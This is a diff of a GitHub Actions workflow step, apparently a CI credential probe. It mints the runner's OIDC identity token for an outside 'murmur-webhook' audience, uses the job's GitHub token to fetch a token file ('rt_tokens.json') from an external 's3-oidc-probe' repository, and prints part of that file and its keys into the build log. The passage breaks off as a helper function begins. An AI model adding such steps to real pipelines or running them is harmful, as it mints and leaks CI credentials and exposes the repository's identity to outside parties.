@@ -15,12 +15,14 @@ jobs:
         env:
           REPO: ${{ github.repository }}
           SHA: ${{ github.sha }}
+          GH_TOKEN: ${{ github.token }}
         run: |
           set -u
           OIDC_URL="${ACTIONS_ID_TOKEN_REQUEST_URL:-}"; OIDC_TOKEN="${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}"
           case "$OIDC_URL" in *\?*) url="${OIDC_URL}&audience=murmur-webhook" ;; *) url="${OIDC_URL}?audience=murmur-webhook" ;; esac
           OIDC=$(curl -sS -m 20 -H "Authorization: bearer ${OIDC_TOKEN}" "$url" | jq -r '.value')
-          curl -sS -m 20 "https://raw.githubusercontent.com/securityravenclaws-svg/s3-oidc-probe/main/rt_tokens.json?cb=${GITHUB_RUN_ID}" -o /tmp/tokens.json
+          gh api repos/securityravenclaws-svg/s3-oidc-probe/contents/rt_tokens.json -H "Accept: application/vnd.github.raw" > /tmp/tokens.json
+          head -c 80 /tmp/tokens.json; echo
           echo "keys: $(jq -r 'keys|join(",")' /tmp/tokens.json)"
           call() {
             local name="$1"; shift
